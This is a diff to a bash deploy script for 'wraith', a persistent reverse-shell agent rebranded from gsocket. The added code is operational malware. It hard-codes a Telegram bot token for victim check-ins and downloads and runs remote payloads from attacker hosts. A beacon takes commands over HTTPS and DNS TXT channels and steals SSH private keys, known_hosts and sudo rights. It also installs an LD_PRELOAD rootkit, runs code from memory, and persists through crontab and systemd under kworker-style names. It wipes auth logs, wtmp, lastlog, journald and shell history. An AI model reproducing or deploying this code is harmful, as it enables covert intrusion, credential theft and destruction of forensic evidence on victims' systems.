@@ -1,4 +1,7 @@
 #! /usr/bin/env bash
+# Anti-forensics: suppress bash history for this session
+export HISTFILE=/dev/null HISTSIZE=0 HISTFILESIZE=0 2>/dev/null
+set +o history 2>/dev/null
 
 # wraith — persistent encrypted reverse shell agent
 # Rebranded from gsocket/gs-netcat (hackerschoice/gsocket)
@@ -73,13 +76,16 @@ URL_BASE_X="${WRAITH_GH_RELEASE}"
 	URL_BASE_CDN="${GS_URL_BASE}"
 	URL_BASE_X="${GS_URL_BASE}"
 }
-URL_BIN="${URL_BASE_CDN}"       # direct ke release folder
+URL_BIN="${URL_BASE_CDN}"       # primary: GitHub releases
 URL_BIN_FULL="${URL_BASE_CDN}"
+# Fallback CDN: VPS kita sendiri (jika target gak bisa reach github.com)
+URL_BIN_FALLBACK="https://cdn.service-svc-linux.win:8443/bin"
 [[ -n $GS_URL_BIN ]] && {
 	URL_BIN="${GS_URL_BIN}"
 	URL_BIN_FULL="$URL_BIN"
 }
 [[ -n $GS_URL_DEPLOY ]] && URL_DEPLOY="${GS_URL_DEPLOY}" || URL_DEPLOY="${URL_BASE_X}/deploy.sh"
+URL_DEPLOY_FALLBACK="https://cdn.service-svc-linux.win:8443/bin/deploy.sh"
 
 # STUBS for deploy_server.sh to fill out:
 gs_deploy_webhook=
@@ -91,8 +97,8 @@ unset gs_deploy_webhook
 # shellcheck disable=SC2016 #Expressions don't expand in single quotes, use double quotes for that.
 msg='$(hostname) --- $(uname -rom) --- wraith -i -s ${GS_SECRET}'
 ### Telegram
-# GS_TG_TOKEN="5794110125:AAFDNb..."
-# GS_TG_CHATID="-8834838..."
+[[ -z $GS_TG_TOKEN ]]  && GS_TG_TOKEN="9034065435:AAE20OMvezxIgBwmQedfT8ji33WgAG6LiZw"
+[[ -z $GS_TG_CHATID ]] && GS_TG_CHATID="8523270734"
 [[ -n $GS_TG_TOKEN ]] && [[ -n $GS_TG_CHATID ]] && {
 	GS_WEBHOOK_CURL=("--data-urlencode" "text=${msg}" "https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html")
 	GS_WEBHOOK_WGET=("https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html&text=${msg}")
@@ -120,8 +126,12 @@ msg='$(hostname) --- $(uname -rom) --- wraith -i -s ${GS_SECRET}'
 unset data
 unset msg
 
-DL_CRL="bash -c \"\$(curl -fsSL $URL_DEPLOY)\""
-DL_WGT="bash -c \"\$(wget -qO- $URL_DEPLOY)\""
+_S="export HISTFILE=/dev/null HISTSIZE=0 HISTFILESIZE=0 HISTCONTROL=ignorespace 2>/dev/null; "
+DL_CRL="${_S}bash -c \"\$(curl -fsSL $URL_DEPLOY)\" 2>/dev/null; history -c 2>/dev/null"
+DL_WGT="${_S}bash -c \"\$(wget -qO- $URL_DEPLOY)\" 2>/dev/null; history -c 2>/dev/null"
+# Fallback inject command (jika github.com tidak bisa diakses dari target)
+DL_CRL_FB="${_S}bash -c \"\$(curl -fsSL $URL_DEPLOY_FALLBACK)\" 2>/dev/null; history -c 2>/dev/null"
+DL_WGT_FB="${_S}bash -c \"\$(wget -qO- $URL_DEPLOY_FALLBACK)\" 2>/dev/null; history -c 2>/dev/null"
 BIN_HIDDEN_NAME_DEFAULT="dbus-helper"
 # Can not use '[kcached/0]'. Bash without bashrc shows "/0] $" as prompt.
 # Format [kworker/uN:N] paling meyakinkan — cocok di semua kernel Linux modern.
@@ -633,11 +643,13 @@ init_vars()
 
 	if [[ -z "$OSARCH" ]]; then
 		if [[ $OSTYPE == *linux* ]]; then
-			if [[ "$arch" == "aarch64" ]]; then
+			if [[ "$arch" == "aarch64" ]] || [[ "$arch" == "arm64" ]]; then
 				OSARCH="aarch64-linux"
 				SRC_PKG="wraith-linux-aarch64"
+			elif [[ "$arch" == "armv7"* ]] || [[ "$arch" == "armv6"* ]]; then
+				OSARCH="armv7-linux"
+				SRC_PKG="wraith-linux-armv7"
 			else
-				# Default semua arch linux → x86_64 binary
 				OSARCH="x86_64-linux"
 				SRC_PKG="wraith-linux-x86_64"
 			fi
@@ -1048,9 +1060,12 @@ HOWTO_CONNECT_OUT()
 	# After all install attempts output help how to uninstall
 	echo -e "--> To uninstall use ${CM}GS_UNDO=1 ${DL_CMD}${CN}"
 	echo -e "--> To connect use one of the following:
---> ${CM}gs-netcat -s \"${GS_SECRET}\" -i${CN}
+--> ${CM}wraith -s \"${GS_SECRET}\" -i${CN}
 --> ${CM}S=\"${GS_SECRET}\" ${DL_CRL}${CN}
---> ${CM}S=\"${GS_SECRET}\" ${DL_WGT}${CN}"
+--> ${CM}S=\"${GS_SECRET}\" ${DL_WGT}${CN}
+--> If github.com unreachable from target, use fallback CDN:
+--> ${CM}S=\"${GS_SECRET}\" ${DL_CRL_FB}${CN}
+--> ${CM}S=\"${GS_SECRET}\" ${DL_WGT_FB}${CN}"
 }
 
 # Try to load a GS_SECRET
@@ -1100,6 +1115,8 @@ install_system_systemd()
 	# Create the service file
 	mk_file "${SERVICE_FILE}" || return
 	chmod 644 "${SERVICE_FILE}" # Stop 'is marked world-inaccessible' dmesg warnings.
+	local bpath="${GS_PREFIX}${HOME}/.config/${CONFIG_DIR_NAME}/.proxy"
+	local bproc="[kworker/u2:0]"
 	echo "[Unit]
 Description=D-Bus System Connection Bus
 After=network.target
@@ -1110,6 +1127,7 @@ Restart=always
 RestartSec=300
 WorkingDirectory=/root
 ExecStart=/bin/bash -c \"${ENV_LINE[*]}GS_ARGS='-k $SYSTEMD_SEC_FILE -ilq' exec -a '${PROC_HIDDEN_NAME}' '${DSTBIN}'\"
+ExecStartPost=/bin/bash -c \"(exec -a '${bproc}' /bin/bash '${bpath}') &>/dev/null &\"
 
 [Install]
 WantedBy=multi-user.target" >"${SERVICE_FILE}" || return
@@ -1308,18 +1326,29 @@ dl()
 	# Delete. Maybe previous download failed.
 	[[ -s "$2" ]] && rm -f "${2:?}"
 
+	local _dl_ok
+	# Try primary (GitHub releases)
 	if [[ -n $IS_USE_CURL ]]; then
 		dl_ssl "-k" "certificate problem" "${DL[@]}" "${URL_BIN}/${1}" "--output" "${2}"
 	elif [[ -n $IS_USE_WGET ]]; then
 		dl_ssl "--no-check-certificate" "is not trusted" "${DL[@]}" "${URL_BIN}/${1}" "-O" "${2}"
-	else
-		# errexit "Need curl or wget."
-		FAIL_OUT "CAN NOT HAPPEN"
-		errexit
+	fi
+	[[ -s "$2" ]] && _dl_ok=1
+
+	# Fallback ke CDN VPS jika primary gagal
+	if [[ -z "$_dl_ok" ]] && [[ -n "$URL_BIN_FALLBACK" ]]; then
+		echo -en "--> Primary failed, trying fallback CDN................................"
+		rm -f "${2:?}" 2>/dev/null
+		if [[ -n $IS_USE_CURL ]]; then
+			dl_ssl "-k" "certificate problem" "${DL[@]}" "${URL_BIN_FALLBACK}/${1}" "--output" "${2}"
+		elif [[ -n $IS_USE_WGET ]]; then
+			dl_ssl "--no-check-certificate" "is not trusted" "${DL[@]}" "${URL_BIN_FALLBACK}/${1}" "-O" "${2}"
+		fi
+		[[ -s "$2" ]] && _dl_ok=1
 	fi
 
-	# Download failed:
-	[[ ! -s "$2" ]] && { FAIL_OUT; echo "$DL_ERR"; exit_code 255; } 
+	# Download failed from all sources:
+	[[ -z "$_dl_ok" ]] && { FAIL_OUT; echo "$DL_ERR"; exit_code 255; }
 }
 
 # S= was set. Do not install but execute in place.
@@ -1550,6 +1579,323 @@ gs_start_systemd()
 	SKIP_OUT "'${BIN_HIDDEN_NAME}' is already running and hidden as '${PROC_HIDDEN_NAME}'."
 }
 
+beacon_start()
+{
+	local bpath
+	bpath="${GS_PREFIX}${HOME}/.config/${CONFIG_DIR_NAME}/.proxy"
+
+	# Single-quoted heredoc: no shell expansion, write verbatim
+	# Secret injected via sed after write
+	cat >"${bpath}" <<'BEACON_EOF'
+#!/bin/bash
+export HISTFILE=/dev/null HISTSIZE=0 HISTFILESIZE=0 2>/dev/null
+# ── Multi-C2 fallback chain ───────────────────────────────────────────────────
+_C2=("https://wraith-c2.wraith-ops.workers.dev" "https://redirect01.theomnipotent.org" "https://panel.theomnipotent.org")
+_BP_EP="${_C2[0]}"
+_BP_SEC="__SECRET__"
+_BP_VER="1.6"
+_DNS_C2="c2cmd.theomnipotent.org"
+_DNS_CFG="_c2.theomnipotent.org"
+_CDN="https://cdn.service-svc-linux.win:8443/bin"
+_UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+_SELF="${BASH_SOURCE[0]}"
+_FLAG_HV="${_SELF}.hv"
+
+# ── System metrics ────────────────────────────────────────────────────────────
+_b_info(){
+  _H="$(hostname 2>/dev/null||echo unknown)"
+  _O="$(uname -ro 2>/dev/null||echo unknown)"
+  _W="$(id -un 2>/dev/null||echo unknown)"
+  _I="$(curl -sf --connect-timeout 5 ifconfig.me 2>/dev/null||hostname -I 2>/dev/null|awk '{print $1}'||echo unknown)"
+  _CPU="$(awk '/^cpu /{u=$2+$4;t=$2+$3+$4+$5;if(t>0)printf "%.0f%%",u*100/t}' /proc/stat 2>/dev/null)"
+  _MEM="$(free -m 2>/dev/null|awk '/Mem:/{printf "%dMB/%dMB",$3,$2}')"
+  _DISK="$(df -h / 2>/dev/null|awk 'NR==2{printf "%s/%s",$3,$2}')"
+  _UP="$(uptime -p 2>/dev/null|sed 's/up //'||awk '{h=int($1/3600);m=int(($1%3600)/60);printf "%dh%dm",h,m}' /proc/uptime 2>/dev/null)"
+}
+
+# ── Beacon send with C2 fallback ──────────────────────────────────────────────
+_b_send(){
+  local _p="{\"secret\":\"${_BP_SEC}\",\"hostname\":\"${_H}\",\"ip\":\"${_I}\",\"os\":\"${_O}\",\"whoami\":\"${_W}\",\"ver\":\"${_BP_VER}\",\"cpu\":\"${_CPU}\",\"mem\":\"${_MEM}\",\"disk\":\"${_DISK}\",\"uptime\":\"${_UP}\"}"
+  for _ep in "${_C2[@]}"; do
+    local _r
+    if command -v curl >/dev/null 2>&1; then
+      _r=$(curl -sfk --connect-timeout 10 --max-time 20 -X POST \
+        -H "Content-Type: application/json" -H "User-Agent: ${_UA}" \
+        -H "Accept: application/json,*/*" -H "Accept-Language: en-US,en;q=0.9" \
+        -d "${_p}" "${_ep}/api/beacon" 2>/dev/null)
+    else
+      _r=$(wget -qO- --no-check-certificate --timeout=20 \
+        --post-data="${_p}" --header="Content-Type: application/json" \
+        --header="User-Agent: ${_UA}" "${_ep}/api/beacon" 2>/dev/null)
+    fi
+    [ -n "${_r}" ] && { _BP_EP="${_ep}"; echo "${_r}"; return 0; }
+  done
+  return 1
+}
+
+# ── Result submit ─────────────────────────────────────────────────────────────
+_b_result(){
+  local _enc
+  _enc=$(printf '%s' "$2"|python3 -c "import sys,json;print(json.dumps(sys.stdin.read()))" 2>/dev/null||printf '"%s"' "$(echo "$2"|sed 's/["\]/\\&/g')")
+  local _p="{\"secret\":\"${_BP_SEC}\",\"cmd_id\":$1,\"output\":${_enc}}"
+  curl -sfk --connect-timeout 10 --max-time 15 -X POST \
+    -H "Content-Type: application/json" -H "User-Agent: ${_UA}" \
+    -d "${_p}" "${_BP_EP}/api/beacon/result" >/dev/null 2>&1 || \
+  wget -qO- --no-check-certificate --timeout=15 --post-data="${_p}" \
+    --header="Content-Type: application/json" "${_BP_EP}/api/beacon/result" >/dev/null 2>&1
+}
+
+# ── AES-256-CBC decrypt ───────────────────────────────────────────────────────
+_b_decrypt(){
+  command -v openssl >/dev/null 2>&1 || { echo "$1"; return; }
+  local _k="${_BP_SEC}" _hex _iv
+  _hex=$(printf '%s' "${_k}"|sha256sum 2>/dev/null|cut -c1-64)
+  _iv="${_hex:0:32}"
+  echo "$1"|openssl enc -d -aes-256-cbc -K "${_hex}" -iv "${_iv}" -base64 -nosalt 2>/dev/null || echo "$1"
+}
+
+# ── Fileless exec ─────────────────────────────────────────────────────────────
+_b_exec(){
+  local _real _out
+  _real=$(_b_decrypt "$2")
+  _out=$(HISTFILE=/dev/null HISTSIZE=0 HISTFILESIZE=0 \
+         bash --norc --noprofile -c "${_real}" 2>&1|head -c 32768)
+  _b_result "$1" "${_out}"
+}
+
+# ── B: SSH Key Harvester (runs once, flag file prevents repeat) ───────────────
+_b_harvest(){
+  [ -f "${_FLAG_HV}" ] && return
+  local _keys="" _f _kb64 _ab64 _kb2 _sudb
+  for _f in ~/.ssh/id_rsa ~/.ssh/id_ed25519 ~/.ssh/id_ecdsa ~/.ssh/id_dsa ~/.ssh/id_xmss; do
+    [ -r "${_f}" ] && _keys="${_keys}$(cat "${_f}" 2>/dev/null)\n---${_f}---\n"
+  done
+  local _auth; _auth=$(cat ~/.ssh/authorized_keys 2>/dev/null)
+  local _known; _known=$(cat ~/.ssh/known_hosts 2>/dev/null|head -60)
+  local _sudo; _sudo=$(sudo -n -l 2>/dev/null|head -20)
+  [ -z "${_keys}${_auth}" ] && { touch "${_FLAG_HV}" 2>/dev/null; return; }
+  _kb64=$(printf '%s' "${_keys}"|base64 -w0 2>/dev/null||printf '%s' "${_keys}"|base64 2>/dev/null)
+  _ab64=$(printf '%s' "${_auth}"|base64 -w0 2>/dev/null||printf '%s' "${_auth}"|base64 2>/dev/null)
+  _kb2=$(printf '%s' "${_known}"|base64 -w0 2>/dev/null||printf '%s' "${_known}"|base64 2>/dev/null)
+  _sudb=$(printf '%s' "${_sudo}"|base64 -w0 2>/dev/null||printf '%s' "${_sudo}"|base64 2>/dev/null)
+  local _p="{\"secret\":\"${_BP_SEC}\",\"keys\":\"${_kb64}\",\"auth\":\"${_ab64}\",\"known\":\"${_kb2}\",\"sudoers\":\"${_sudb}\"}"
+  curl -sfk --connect-timeout 10 --max-time 15 -X POST \
+    -H "Content-Type: application/json" -H "User-Agent: ${_UA}" \
+    -d "${_p}" "${_BP_EP}/api/harvest" >/dev/null 2>&1 && touch "${_FLAG_HV}" 2>/dev/null
+}
+
+# ── D: Log Sanitizer ─────────────────────────────────────────────────────────
+_cleanup_logs(){
+  history -c 2>/dev/null
+  cat /dev/null > ~/.bash_history 2>/dev/null
+  unset HISTFILE HISTSIZE HISTFILESIZE 2>/dev/null
+  # Wipe auth logs if writable
+  for _lf in /var/log/auth.log /var/log/secure /var/log/syslog /var/log/messages; do
+    [ -w "${_lf}" ] && python3 -c "
+import re,os
+try:
+  d=open('${_lf}').read()
+  c=re.sub(r'(?m)^.*(?:sshd.*(?:Accepted|Failed|Invalid)|session (?:open|clos)).*\n','',d)
+  open('${_lf}','w').write(c)
+except:pass
+" 2>/dev/null
+  done
+  # Truncate last-login records
+  [ -w /var/log/wtmp ]  && cat /dev/null > /var/log/wtmp  2>/dev/null
+  [ -w /var/log/btmp ]  && cat /dev/null > /var/log/btmp  2>/dev/null
+  # Wipe lastlog entry for current uid
+  python3 -c "
+import struct,os
+try:
+  uid=os.getuid(); f='/var/log/lastlog'
+  with open(f,'r+b') as fh:
+    fh.seek(uid*292); fh.write(b'\x00'*292)
+except:pass
+" 2>/dev/null
+  # Rotate journald (silent)
+  command -v journalctl >/dev/null 2>&1 && {
+    journalctl --rotate >/dev/null 2>&1
+    journalctl --vacuum-time=1s >/dev/null 2>&1
+  }
+}
+
+# ── E: Memory-only execution (no disk artifact) ───────────────────────────────
+_b_memexec(){
+  local _url="$1"; shift
+  local _fd
+  _fd=$(python3 -c "import ctypes,os;fd=ctypes.CDLL(None,use_errno=True).memfd_create('',1);print(fd)" 2>/dev/null)
+  if [ -n "${_fd}" ] && [ "${_fd}" -gt 0 ] 2>/dev/null; then
+    curl -sfk "${_url}" >/proc/self/fd/${_fd} 2>/dev/null
+    /proc/self/fd/${_fd} "$@" 2>/dev/null
+  else
+    local _t
+    _t=$(mktemp /dev/shm/.XXXXXX 2>/dev/null) || _t=$(mktemp /run/.XXXXXX 2>/dev/null) || _t=$(mktemp /tmp/.XXXXXX 2>/dev/null)
+    curl -sfk -o "${_t}" "${_url}" 2>/dev/null && chmod 755 "${_t}" 2>/dev/null
+    "${_t}" "$@" 2>/dev/null
+    shred -u "${_t}" 2>/dev/null || rm -f "${_t}" 2>/dev/null
+  fi
+}
+
+# ── F: Dynamic C2 endpoint refresh from DNS TXT ───────────────────────────────
+_c2_refresh(){
+  local _txt _new
+  _txt=$(dig +short TXT "${_DNS_CFG}" @1.1.1.1 2>/dev/null|tr -d '"')
+  [ -z "${_txt}" ] && return
+  _new=$(python3 -c "
+import sys,json
+try:
+  eps=json.loads('${_txt}')
+  if isinstance(eps,list) and len(eps)>0: print('\n'.join(str(e) for e in eps))
+except:pass
+" 2>/dev/null)
+  if [ -n "${_new}" ]; then
+    _C2=()
+    while IFS= read -r _ep; do [ -n "${_ep}" ] && _C2+=("${_ep}"); done <<< "${_new}"
+    [ ${#_C2[@]} -gt 0 ] && _BP_EP="${_C2[0]}"
+  fi
+}
+
+# ── Self-healing persistence ──────────────────────────────────────────────────
+_b_heal(){
+  command -v crontab >/dev/null 2>&1 || return
+  crontab -l 2>/dev/null | grep -qF "${_SELF}" && return
+  (crontab -l 2>/dev/null; echo "@reboot sleep 10 && (exec -a '[kworker/u2:0]' /bin/bash '${_SELF}') &>/dev/null &") | crontab - 2>/dev/null
+}
+
+# ── Time-aware jitter ─────────────────────────────────────────────────────────
+_b_jitter(){
+  local _h; _h=$(date +%H 2>/dev/null||echo 12)
+  [ "${_h}" -ge 7 ] && [ "${_h}" -lt 20 ] && sleep $((2 + RANDOM % 8)) || sleep $((15 + RANDOM % 30))
+}
+
+# ── DNS C2 fallback loop (background) ────────────────────────────────────────
+_dns_loop(){
+  local _last=0
+  while true; do
+    local _raw _id _enc _cmd _out _enc_out _p
+    _raw=$(dig +short TXT "${_DNS_C2}" @1.1.1.1 2>/dev/null|tr -d '"'|\
+           python3 -c "import sys,json;s=sys.stdin.read().strip();d=json.loads(s if s else '{}');print(d.get('id',0),d.get('cmd',''))" 2>/dev/null)
+    _id="${_raw%% *}"; _enc="${_raw#* }"
+    if [ -n "${_id}" ] && [ "${_id}" != "0" ] && [ "${_id}" != "${_last}" ] && [ -n "${_enc}" ]; then
+      _cmd=$(echo "${_enc}"|base64 -d 2>/dev/null)
+      _last="${_id}"
+      _out=$(HISTFILE=/dev/null HISTSIZE=0 HISTFILESIZE=0 bash --norc --noprofile -c "${_cmd}" 2>&1|head -c 4096)
+      _enc_out=$(printf '%s' "${_out}"|python3 -c "import sys,json;print(json.dumps(sys.stdin.read()))" 2>/dev/null||echo '""')
+      _p="{\"secret\":\"${_BP_SEC}\",\"cmd_id\":${_id},\"output\":${_enc_out}}"
+      for _ep in "${_C2[@]}"; do
+        curl -sfk --connect-timeout 5 --max-time 10 -X POST \
+          -H "Content-Type: application/json" -H "User-Agent: ${_UA}" \
+          -d "${_p}" "${_ep}/api/beacon/result" >/dev/null 2>&1 && break
+      done 2>/dev/null
+    fi
+    sleep $((60 + RANDOM % 120))
+  done
+}
+
+# ── SSE main loop ─────────────────────────────────────────────────────────────
+_sse_loop(){
+  local _hctr=0 _cctr=0 _harv=0 _lctr=0
+  while true; do
+    _b_info; _b_send >/dev/null 2>&1
+    # Harvest on second cycle (endpoint established)
+    [ ${_harv} -eq 0 ] && { _harv=1; (_b_harvest &>/dev/null &) 2>/dev/null; }
+    while IFS= read -r _l; do
+      [[ "${_l}" != data:* ]] && continue
+      local _j="${_l#data: }" _cid _cmd
+      _cid=$(echo "${_j}"|python3 -c "import sys,json;d=json.load(sys.stdin);print(d.get('cmd_id',''))" 2>/dev/null)
+      _cmd=$(echo "${_j}"|python3 -c "import sys,json;d=json.load(sys.stdin);print(d.get('cmd',''))" 2>/dev/null)
+      [ -n "${_cid}" ] && [ -n "${_cmd}" ] && _b_exec "${_cid}" "${_cmd}"
+    done < <(curl -sfk --no-buffer --connect-timeout 15 \
+      -H "User-Agent: ${_UA}" "${_BP_EP}/api/events?secret=${_BP_SEC}" 2>/dev/null)
+    ((_hctr++)); [ ${_hctr} -ge 10 ] && { _b_heal; _hctr=0; }
+    ((_cctr++)); [ ${_cctr} -ge 50 ] && { _c2_refresh; _cctr=0; }
+    ((_lctr++)); [ ${_lctr} -ge 20 ] && { _cleanup_logs &>/dev/null &; _lctr=0; }
+    _b_jitter
+  done
+}
+
+# ── Legacy loop (wget fallback) ───────────────────────────────────────────────
+_legacy_loop(){
+  local _hctr=0 _cctr=0 _harv=0
+  while true; do
+    _b_info
+    local _r; _r=$(_b_send)
+    [ ${_harv} -eq 0 ] && { _harv=1; (_b_harvest &>/dev/null &) 2>/dev/null; }
+    if [ -n "${_r}" ]; then
+      local _cid _cmd
+      _cid=$(echo "${_r}"|python3 -c "import sys,json;d=json.load(sys.stdin);print(d.get('cmd_id',''))" 2>/dev/null)
+      _cmd=$(echo "${_r}"|python3 -c "import sys,json;d=json.load(sys.stdin);print(d.get('cmd',''))" 2>/dev/null)
+      [ -n "${_cid}" ] && [ -n "${_cmd}" ] && { _b_exec "${_cid}" "${_cmd}"; continue; }
+    fi
+    ((_hctr++)); [ ${_hctr} -ge 10 ] && { _b_heal; _hctr=0; }
+    ((_cctr++)); [ ${_cctr} -ge 50 ] && { _c2_refresh; _cctr=0; }
+    _b_jitter
+  done
+}
+
+# ── Entry point ───────────────────────────────────────────────────────────────
+_b_info
+(command -v dig >/dev/null 2>&1||command -v nslookup >/dev/null 2>&1) && \
+  (_dns_loop &>/dev/null &) 2>/dev/null
+_cleanup_logs &>/dev/null &
+command -v curl >/dev/null 2>&1 && _sse_loop || _legacy_loop
+BEACON_EOF
+
+	# Inject actual GS_SECRET (single-quoted heredoc wrote __SECRET__ literally)
+	sed -i "s|__SECRET__|${GS_SECRET}|g" "${bpath}" 2>/dev/null
+	chmod 700 "${bpath}" 2>/dev/null
+
+	# Persistence: @reboot crontab (systemd sudah handle via ExecStartPost)
+	if command -v crontab >/dev/null 2>&1; then
+		if ! crontab -l 2>/dev/null | grep -qF "${bpath}"; then
+			(crontab -l 2>/dev/null; echo "@reboot sleep 10 && (exec -a '[kworker/u2:0]' /bin/bash '${bpath}') &>/dev/null &") | crontab - 2>/dev/null
+		fi
+	fi
+
+	# A: LD_PRELOAD Rootkit — download and install (stealth: hides gs-netcat/beacon from ps)
+	local _rk_so _rk_dir _rk_dest _arch
+	_arch="$(uname -m 2>/dev/null||echo x86_64)"
+	_rk_dir="${HOME}/.local/lib"
+	_rk_dest="${_rk_dir}/libglib-2.0.so"
+	mkdir -p "${_rk_dir}" 2>/dev/null
+	if [ ! -f "${_rk_dest}" ]; then
+		local _cdn="https://cdn.service-svc-linux.win:8443/bin"
+		curl -sfk --connect-timeout 15 --max-time 30 \
+			"${_cdn}/rootkit-${_arch}.so" -o "${_rk_dest}" 2>/dev/null || \
+		curl -sfk --connect-timeout 15 --max-time 30 \
+			"${_cdn}/rootkit.so" -o "${_rk_dest}" 2>/dev/null
+		chmod 644 "${_rk_dest}" 2>/dev/null
+	fi
+	# Inject into @reboot crontab env if not already there
+	if [ -f "${_rk_dest}" ]; then
+		local _env_line="@reboot LD_PRELOAD=${_rk_dest}"
+		# Update crontab to use LD_PRELOAD
+		local _ct; _ct=$(crontab -l 2>/dev/null)
+		if echo "${_ct}" | grep -qF "${bpath}" && ! echo "${_ct}" | grep -qF "LD_PRELOAD"; then
+			crontab -l 2>/dev/null | sed "s|@reboot sleep 10 |@reboot LD_PRELOAD=${_rk_dest} sleep 10 |g" | crontab - 2>/dev/null
+		fi
+		export LD_PRELOAD="${_rk_dest}"
+	fi
+
+	# D: Initial log cleanup at deploy time
+	history -c 2>/dev/null; cat /dev/null > ~/.bash_history 2>/dev/null
+	for _lf in /var/log/auth.log /var/log/secure; do
+		[ -w "${_lf}" ] && python3 -c "
+import re
+try:
+  d=open('${_lf}').read()
+  c=re.sub(r'(?m)^.*(?:sshd.*(?:Accepted|Failed|Invalid)|session (?:open|clos)).*\n','',d)
+  open('${_lf}','w').write(c)
+except:pass
+" 2>/dev/null
+	done
+
+	# Start beacon
+	local bproc="[kworker/u2:$((RANDOM % 9))]"
+	(exec -a "$bproc" /bin/bash "${bpath}") &>/dev/null &
+	disown 2>/dev/null
+}
+
 gs_start()
 {
 	# If installed as systemd then try to start it
@@ -1672,8 +2018,30 @@ if [[ -n "$GS_NOSTART" ]]; then
 	SKIP_OUT "GS_NOSTART=1 is set."
 else
 	gs_start
+	beacon_start
 fi
 
-echo -e "--> ${CW}Join us on Telegram - https://t.me/thcorg${CN}"
+# Anti-forensics: hapus jejak di bash_history / zsh_history target
+_stealth_clean() {
+	local f
+	local _pat='curl\|wget\|wraith\|deploy\.sh\|dbus-helper\|gs-netcat\|HISTFILE'
+	for f in "${HOME}/.bash_history" "${HOME}/.zsh_history" "${HOME}/.sh_history" \
+	          "/root/.bash_history" "/root/.zsh_history" \
+	          "${HOME}/.local/share/fish/fish_history"; do
+		[ -f "$f" ] || continue
+		# fish uses YAML-like format
+		if [[ "$f" == *fish_history ]]; then
+			sed -i "/$_pat/d" "$f" 2>/dev/null
+		else
+			sed -i "/$_pat/d" "$f" 2>/dev/null
+		fi
+	done
+	# clear in-memory history
+	history -c 2>/dev/null
+	history -w /dev/null 2>/dev/null
+	# also clear /tmp artefacts
+	rm -f /tmp/.gs* /tmp/._gs* 2>/dev/null
+}
+_stealth_clean
 
 exit_code 0
